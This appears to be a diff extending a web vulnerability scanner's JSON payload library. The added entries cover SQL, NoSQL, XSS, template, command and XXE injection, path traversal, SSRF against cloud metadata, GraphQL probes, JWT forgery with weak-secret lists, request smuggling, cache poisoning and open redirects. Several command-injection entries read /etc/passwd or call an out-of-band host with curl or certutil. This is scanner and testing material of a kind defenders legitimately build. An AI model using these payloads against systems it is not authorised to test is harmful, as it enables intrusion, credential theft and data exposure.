@@ -33,6 +33,20 @@
       "cwe": "CWE-89"
     },
     {
+      "name": "Error-Based: extractvalue (MySQL)",
+      "type": "error-based",
+      "value": "' AND extractvalue(1,concat(0x7e,(SELECT version())))-- ",
+      "tech": "mysql",
+      "cwe": "CWE-89"
+    },
+    {
+      "name": "Error-Based: updatexml (MySQL)",
+      "type": "error-based",
+      "value": "' AND updatexml(1,concat(0x7e,(SELECT database())),1)-- ",
+      "tech": "mysql",
+      "cwe": "CWE-89"
+    },
+    {
       "name": "Boolean-Based: Single Quote",
       "type": "boolean-based",
       "value_true": "' AND '1'='1",
@@ -51,6 +65,13 @@
       "type": "boolean-based",
       "value_true": "\" OR \"1\"=\"1\" -- ",
       "value_false": "\" OR \"1\"=\"2\" -- ",
+      "cwe": "CWE-89"
+    },
+    {
+      "name": "Boolean-Based: LIKE Bypass",
+      "type": "boolean-based",
+      "value_true": "' AND 'a' LIKE 'a",
+      "value_false": "' AND 'a' LIKE 'b",
       "cwe": "CWE-89"
     },
     {
@@ -94,6 +115,13 @@
       "cwe": "CWE-89"
     },
     {
+      "name": "Time-Based: BENCHMARK (MySQL)",
+      "type": "time-based",
+      "value": "' AND BENCHMARK(5000000,SHA1('v8'))-- ",
+      "tech": "mysql",
+      "cwe": "CWE-89"
+    },
+    {
       "name": "WAF Bypass: Inline Comment",
       "type": "waf-bypass",
       "value": "1'/**/OR/**/'1'='1",
@@ -103,6 +131,38 @@
       "name": "WAF Bypass: Case Variation",
       "type": "waf-bypass",
       "value": "1' oR '1'='1",
+      "cwe": "CWE-89"
+    },
+    {
+      "name": "WAF Bypass: Versioned Inline Comment (MySQL)",
+      "type": "waf-bypass",
+      "value": "1'/*!12345OR*/'1'='1",
+      "tech": "mysql",
+      "cwe": "CWE-89"
+    },
+    {
+      "name": "WAF Bypass: Double-URL-Encoded Quote",
+      "type": "waf-bypass",
+      "value": "1%2527/**/OR/**/1=1-- ",
+      "cwe": "CWE-89"
+    },
+    {
+      "name": "WAF Bypass: Unicode Escape (JSON bodies)",
+      "type": "waf-bypass",
+      "value": "1\\u0027 OR 1=1-- ",
+      "cwe": "CWE-89"
+    },
+    {
+      "name": "WAF Bypass: Backtick Quote (MySQL)",
+      "type": "waf-bypass",
+      "value": "1` OR `1`=`1",
+      "tech": "mysql",
+      "cwe": "CWE-89"
+    },
+    {
+      "name": "WAF Bypass: Null Byte Prefix",
+      "type": "waf-bypass",
+      "value": "1\u0000' OR 1=1-- ",
       "cwe": "CWE-89"
     }
   ],
@@ -160,6 +220,72 @@
       "type": "attribute-based",
       "value": "<a href=\"javascript:alert('XSS-8')\">XSS</a>",
       "cwe": "CWE-79"
+    },
+    {
+      "name": "Autofocus Onfocus (No Script Tag)",
+      "type": "waf-bypass",
+      "value": "<input onfocus=alert('XSS-9') autofocus>",
+      "cwe": "CWE-79"
+    },
+    {
+      "name": "Details Ontoggle (Scriptless)",
+      "type": "waf-bypass",
+      "value": "<details open ontoggle=alert('XSS-10')>",
+      "cwe": "CWE-79"
+    },
+    {
+      "name": "Marquee Onstart (Legacy Engines)",
+      "type": "waf-bypass",
+      "value": "<marquee onstart=alert('XSS-11')>",
+      "cwe": "CWE-79"
+    },
+    {
+      "name": "Mutation XSS: Broken Tag Sandwich",
+      "type": "waf-bypass",
+      "value": "<scr<script>ipt>alert('XSS-12')</scr</script>ipt>",
+      "cwe": "CWE-79"
+    },
+    {
+      "name": "Math Mtext mXSS (Parser Confusion)",
+      "type": "waf-bypass",
+      "value": "<math><mtext><table><mglyph><style><!--</style><img src=x onerror=alert('XSS-13')>",
+      "cwe": "CWE-79"
+    },
+    {
+      "name": "Bidi Override Prefix (RTL Context)",
+      "type": "arabic-context",
+      "value": "‮<script>alert('XSS-14')</script>",
+      "cwe": "CWE-79"
+    },
+    {
+      "name": "Arabic String in Alert (Charset/Encoding Abuse)",
+      "type": "arabic-context",
+      "value": "<img src=x onerror=alert('ثغرة_عربية_15')>",
+      "cwe": "CWE-79"
+    },
+    {
+      "name": "HTML-Encoded Bidi + Arabic Payload",
+      "type": "arabic-context",
+      "value": "&#x202E;<a href=javascript:alert('XSS-16')>رابط</a>",
+      "cwe": "CWE-79"
+    },
+    {
+      "name": "Arabic-Indic Digits in JS String",
+      "type": "arabic-context",
+      "value": "<svg onload=alert('١٢٣٤٥٦٧٨٩٠')>",
+      "cwe": "CWE-79"
+    },
+    {
+      "name": "Srcdoc Iframe (Double Encoding)",
+      "type": "waf-bypass",
+      "value": "<iframe srcdoc=\"&lt;script&gt;alert('XSS-17')&lt;/script&gt;\">",
+      "cwe": "CWE-79"
+    },
+    {
+      "name": "Encoded Alert (No Quotes/Brackets)",
+      "type": "waf-bypass",
+      "value": "<img src=x onerror=alert(String.fromCharCode(88,83,83))>",
+      "cwe": "CWE-79"
     }
   ],
   "ssti": [
@@ -188,6 +314,33 @@
       "type": "math-based",
       "value": "<%= 7*7 %>",
       "expected": "49",
+      "cwe": "CWE-1336"
+    },
+    {
+      "name": "Jinja2 vs Twig String Mult (Jinja2 = 7777777)",
+      "engine": "Jinja2",
+      "tech": "Jinja2",
+      "type": "fingerprint",
+      "value": "{{7*'7'}}",
+      "expected": "7777777",
+      "cwe": "CWE-1336"
+    },
+    {
+      "name": "Twig String Mult (Twig = 49)",
+      "engine": "Twig",
+      "tech": "Twig",
+      "type": "fingerprint",
+      "value": "{{7*'7'}}",
+      "expected": "49",
+      "cwe": "CWE-1336"
+    },
+    {
+      "name": "Jinja2 Object Traversal Probe",
+      "engine": "Jinja2",
+      "tech": "Jinja2",
+      "type": "traversal-probe",
+      "value": "{{ ''.__class__ }}",
+      "expected": "<class 'str'>",
       "cwe": "CWE-1336"
     },
     {
@@ -222,6 +375,41 @@
       "cwe": "CWE-78"
     },
     {
+      "name": "Command Substitution $(id)",
+      "type": "blind",
+      "value": "$(id)",
+      "os": "linux",
+      "cwe": "CWE-78"
+    },
+    {
+      "name": "Backtick Execution",
+      "type": "blind",
+      "value": "`id`",
+      "os": "linux",
+      "cwe": "CWE-78"
+    },
+    {
+      "name": "Newline Separator Bypass",
+      "type": "blind",
+      "value": "\nid",
+      "os": "linux",
+      "cwe": "CWE-78"
+    },
+    {
+      "name": "IFS Variable Space Bypass",
+      "type": "blind",
+      "value": "cat${IFS}/etc/passwd",
+      "os": "linux",
+      "cwe": "CWE-78"
+    },
+    {
+      "name": "PowerShell Execution (Windows)",
+      "type": "blind",
+      "value": "; powershell -Command whoami",
+      "os": "windows",
+      "cwe": "CWE-78"
+    },
+    {
       "name": "Time-Based Blind Ping (Linux)",
       "type": "time-based",
       "value": "& ping -c 5 127.0.0.1",
@@ -240,6 +428,13 @@
       "type": "oob",
       "value": "; curl http://{{oob_url}}",
       "os": "linux",
+      "cwe": "CWE-78"
+    },
+    {
+      "name": "OAST Interaction (Certutil/Windows)",
+      "type": "oob",
+      "value": "& certutil -urlcache -f http://{{oob_url}}",
+      "os": "windows",
       "cwe": "CWE-78"
     }
   ],
@@ -266,9 +461,30 @@
       "cwe": "CWE-22"
     },
     {
+      "name": "Windows win.ini with Dot-Dot-Semicolon",
+      "type": "windows",
+      "value": "..;/..;/..;/..;/windows/win.ini",
+      "expected": "[fonts]",
+      "cwe": "CWE-22"
+    },
+    {
+      "name": "Linux /proc/version",
+      "type": "linux",
+      "value": "../../../../../../../../../proc/version",
+      "expected": "Linux version",
+      "cwe": "CWE-22"
+    },
+    {
       "name": "PHP Filter Wrapper",
       "type": "php-wrapper",
       "value": "php://filter/convert.base64-encode/resource=index.php",
+      "cwe": "CWE-22"
+    },
+    {
+      "name": "Data URI Wrapper",
+      "type": "php-wrapper",
+      "value": "data://text/plain;base64,TEZJIHByb2JlIHY4",
+      "expected": "LFI probe v8",
       "cwe": "CWE-22"
     },
     {
@@ -293,6 +509,24 @@
       "cwe": "CWE-918"
     },
     {
+      "name": "All-Zeros Bypass",
+      "type": "inband",
+      "value": "http://0.0.0.0/",
+      "cwe": "CWE-918"
+    },
+    {
+      "name": "IPv6 Loopback",
+      "type": "inband",
+      "value": "http://[::1]/",
+      "cwe": "CWE-918"
+    },
+    {
+      "name": "Decimal IP Bypass",
+      "type": "inband",
+      "value": "http://2130706433/",
+      "cwe": "CWE-918"
+    },
+    {
       "name": "Cloud Metadata v1",
       "type": "inband",
       "value": "http://169.254.169.254/latest/meta-data/",
@@ -303,9 +537,14 @@
       "type": "inband",
       "value": "http://169.254.169.254/latest/api/token",
       "cwe": "CWE-918"
+    },
+    {
+      "name": "GCP Metadata",
+      "type": "inband",
+      "value": "http://metadata.google.internal/computeMetadata/v1/",
+      "cwe": "CWE-918"
     }
   ],
-
   "xxe": [
     {
       "name": "XXE: File Disclosure (Linux)",
@@ -319,6 +558,354 @@
       "type": "oob",
       "value": "<?xml version=\"1.0\"?><!DOCTYPE root [<!ENTITY % remote SYSTEM \"http://{{oob_url}}/xxe_test\"> %remote;]><root>test</root>",
       "cwe": "CWE-611"
+    }
+  ],
+  "graphql": [
+    {
+      "name": "Typename Probe (Endpoint Confirmation)",
+      "type": "probe",
+      "value": "{__typename}",
+      "expected": "__typename",
+      "cwe": "CWE-200"
+    },
+    {
+      "name": "Introspection Query (Schema Exposure)",
+      "type": "introspection",
+      "value": "query IntrospectionQuery { __schema { queryType { name } mutationType { name } types { name } } }",
+      "expected": "__schema",
+      "cwe": "CWE-200"
+    },
+    {
+      "name": "Field Suggestion Error Leak",
+      "type": "fingerprint",
+      "value": "{ userrrr }",
+      "expected": "Did you mean",
+      "cwe": "CWE-209"
+    },
+    {
+      "name": "Alias Batching DoS (10x in One Request)",
+      "type": "dos-probe",
+      "value": "[{\"query\":\"{__typename}\"},{\"query\":\"{__typename}\"},{\"query\":\"{__typename}\"},{\"query\":\"{__typename}\"},{\"query\":\"{__typename}\"},{\"query\":\"{__typename}\"},{\"query\":\"{__typename}\"},{\"query\":\"{__typename}\"},{\"query\":\"{__typename}\"},{\"query\":\"{__typename}\"}]",
+      "cwe": "CWE-400"
+    },
+    {
+      "name": "Parser Load Probe (20 Fields)",
+      "type": "dos-probe",
+      "value": "{__typename __typename __typename __typename __typename __typename __typename __typename __typename __typename __typename __typename __typename __typename __typename __typename __typename __typename __typename __typename}",
+      "cwe": "CWE-400"
+    },
+    {
+      "name": "Mutation Surface Probe",
+      "type": "probe",
+      "value": "mutation { __typename }",
+      "cwe": "CWE-200"
+    },
+    {
+      "name": "String Argument SQL Injection",
+      "type": "injection",
+      "value": "query q($n: String) { user(name: \"' OR 1=1--\") { id } }",
+      "cwe": "CWE-89"
+    }
+  ],
+  "jwt": [
+    {
+      "name": "alg=none Signature Bypass",
+      "type": "alg-none",
+      "value": "none",
+      "cwe": "CWE-347"
+    },
+    {
+      "name": "kid Header Path Traversal",
+      "type": "kid-injection",
+      "value": "../../dev/null",
+      "cwe": "CWE-22"
+    },
+    {
+      "name": "jku Header SSRF Probe (OOB)",
+      "type": "jku-oob",
+      "value": "http://{{oob_domain}}/jwks.json",
+      "cwe": "CWE-918"
+    },
+    {
+      "name": "Weak Secret: jwt.io default",
+      "type": "weak-secret",
+      "value": "your-256-bit-secret",
+      "cwe": "CWE-321"
+    },
+    {
+      "name": "Weak Secret: secret",
+      "type": "weak-secret",
+      "value": "secret",
+      "cwe": "CWE-321"
+    },
+    {
+      "name": "Weak Secret: jwt_secret",
+      "type": "weak-secret",
+      "value": "jwt_secret",
+      "cwe": "CWE-321"
+    },
+    {
+      "name": "Weak Secret: key",
+      "type": "weak-secret",
+      "value": "key",
+      "cwe": "CWE-321"
+    },
+    {
+      "name": "Weak Secret: password",
+      "type": "weak-secret",
+      "value": "password",
+      "cwe": "CWE-321"
+    },
+    {
+      "name": "Weak Secret: changeme",
+      "type": "weak-secret",
+      "value": "changeme",
+      "cwe": "CWE-321"
+    },
+    {
+      "name": "Weak Secret: 123456",
+      "type": "weak-secret",
+      "value": "123456",
+      "cwe": "CWE-321"
+    },
+    {
+      "name": "Weak Secret: 1234567890",
+      "type": "weak-secret",
+      "value": "1234567890",
+      "cwe": "CWE-321"
+    },
+    {
+      "name": "Weak Secret: admin",
+      "type": "weak-secret",
+      "value": "admin",
+      "cwe": "CWE-321"
+    },
+    {
+      "name": "Weak Secret: qwerty",
+      "type": "weak-secret",
+      "value": "qwerty",
+      "cwe": "CWE-321"
+    },
+    {
+      "name": "Weak Secret: supersecret",
+      "type": "weak-secret",
+      "value": "supersecret",
+      "cwe": "CWE-321"
+    },
+    {
+      "name": "Weak Secret: secretkey",
+      "type": "weak-secret",
+      "value": "secretkey",
+      "cwe": "CWE-321"
+    },
+    {
+      "name": "Weak Secret: secret-key",
+      "type": "weak-secret",
+      "value": "secret-key",
+      "cwe": "CWE-321"
+    },
+    {
+      "name": "Weak Secret: mysecret",
+      "type": "weak-secret",
+      "value": "mysecret",
+      "cwe": "CWE-321"
+    },
+    {
+      "name": "Weak Secret: jwt",
+      "type": "weak-secret",
+      "value": "jwt",
+      "cwe": "CWE-321"
+    },
+    {
+      "name": "Weak Secret: token",
+      "type": "weak-secret",
+      "value": "token",
+      "cwe": "CWE-321"
+    },
+    {
+      "name": "Weak Secret: auth",
+      "type": "weak-secret",
+      "value": "auth",
+      "cwe": "CWE-321"
+    },
+    {
+      "name": "Weak Secret: signature",
+      "type": "weak-secret",
+      "value": "signature",
+      "cwe": "CWE-321"
+    },
+    {
+      "name": "Weak Secret: development",
+      "type": "weak-secret",
+      "value": "development",
+      "cwe": "CWE-321"
+    },
+    {
+      "name": "Weak Secret: dev",
+      "type": "weak-secret",
+      "value": "dev",
+      "cwe": "CWE-321"
+    },
+    {
+      "name": "Weak Secret: test",
+      "type": "weak-secret",
+      "value": "test",
+      "cwe": "CWE-321"
+    },
+    {
+      "name": "Weak Secret: all-zero hex",
+      "type": "weak-secret",
+      "value": "00000000000000000000000000000000",
+      "cwe": "CWE-321"
+    },
+    {
+      "name": "Weak Secret: null",
+      "type": "weak-secret",
+      "value": "null",
+      "cwe": "CWE-321"
+    }
+  ],
+  "request_smuggling": [
+    {
+      "name": "CL.TE Probe Body",
+      "type": "cl-te",
+      "value": "0\r\n\r\nX",
+      "cwe": "CWE-444"
+    },
+    {
+      "name": "TE.CL Probe Body",
+      "type": "te-cl",
+      "value": "5\r\nGHOST\r\n0\r\n\r\nX",
+      "cwe": "CWE-444"
+    },
+    {
+      "name": "TE Header Obfuscation (Space Before Colon)",
+      "type": "te-obfuscate",
+      "value": "Transfer-Encoding : chunked",
+      "cwe": "CWE-444"
+    }
+  ],
+  "cache_poisoning": [
+    {
+      "name": "Unkeyed: X-Forwarded-Host",
+      "type": "unkeyed-header",
+      "value": "X-Forwarded-Host",
+      "cwe": "CWE-79"
+    },
+    {
+      "name": "Unkeyed: X-Forwarded-Scheme",
+      "type": "unkeyed-header",
+      "value": "X-Forwarded-Scheme",
+      "cwe": "CWE-79"
+    },
+    {
+      "name": "Unkeyed: X-Original-URL",
+      "type": "unkeyed-header",
+      "value": "X-Original-URL",
+      "cwe": "CWE-79"
+    },
+    {
+      "name": "Unkeyed: X-Rewrite-URL",
+      "type": "unkeyed-header",
+      "value": "X-Rewrite-URL",
+      "cwe": "CWE-79"
+    },
+    {
+      "name": "Unkeyed: X-Host",
+      "type": "unkeyed-header",
+      "value": "X-Host",
+      "cwe": "CWE-79"
+    },
+    {
+      "name": "Unkeyed: X-Forwarded-Server",
+      "type": "unkeyed-header",
+      "value": "X-Forwarded-Server",
+      "cwe": "CWE-79"
+    },
+    {
+      "name": "Web Cache Deception: style.css",
+      "type": "wcd-suffix",
+      "value": "/style.css",
+      "cwe": "CWE-524"
+    },
+    {
+      "name": "Web Cache Deception: logo.png",
+      "type": "wcd-suffix",
+      "value": "/logo.png",
+      "cwe": "CWE-524"
+    },
+    {
+      "name": "Web Cache Deception: profile.css",
+      "type": "wcd-suffix",
+      "value": "/profile.css",
+      "cwe": "CWE-524"
+    }
+  ],
+  "nosql": [
+    {
+      "name": "Operator: $ne (MongoDB)",
+      "type": "operator",
+      "operator": "$ne",
+      "operand": "zz-invalid-user",
+      "cwe": "CWE-943"
+    },
+    {
+      "name": "Operator: $gt empty (MongoDB)",
+      "type": "operator",
+      "operator": "$gt",
+      "operand": "",
+      "cwe": "CWE-943"
+    },
+    {
+      "name": "Operator: $regex wildcard (MongoDB)",
+      "type": "operator",
+      "operator": "$regex",
+      "operand": ".*",
+      "cwe": "CWE-943"
+    },
+    {
+      "name": "JS Injection: OR always-true",
+      "type": "js",
+      "value": "'||'1'=='1",
+      "cwe": "CWE-943"
+    },
+    {
+      "name": "JS Injection: comment terminate",
+      "type": "js",
+      "value": "';return true==true;//",
+      "cwe": "CWE-943"
+    },
+    {
+      "name": "Error-Based: Mongo markers",
+      "type": "error-based",
+      "value": "' \"( $ne: 1 )\" --",
+      "cwe": "CWE-943"
+    }
+  ],
+  "open_redirect": [
+    {
+      "name": "Absolute External URL",
+      "type": "absolute",
+      "value": "https://example.org/{{nonce}}",
+      "cwe": "CWE-601"
+    },
+    {
+      "name": "Protocol-relative URL",
+      "type": "absolute",
+      "value": "//example.org/{{nonce}}",
+      "cwe": "CWE-601"
+    },
+    {
+      "name": "Backslash Trick",
+      "type": "absolute",
+      "value": "/\\example.org/{{nonce}}",
+      "cwe": "CWE-601"
+    },
+    {
+      "name": "URL-encoded Scheme",
+      "type": "bypass",
+      "value": "https://example.org%2f%2f{{nonce}}",
+      "cwe": "CWE-601"
     }
   ]
 }
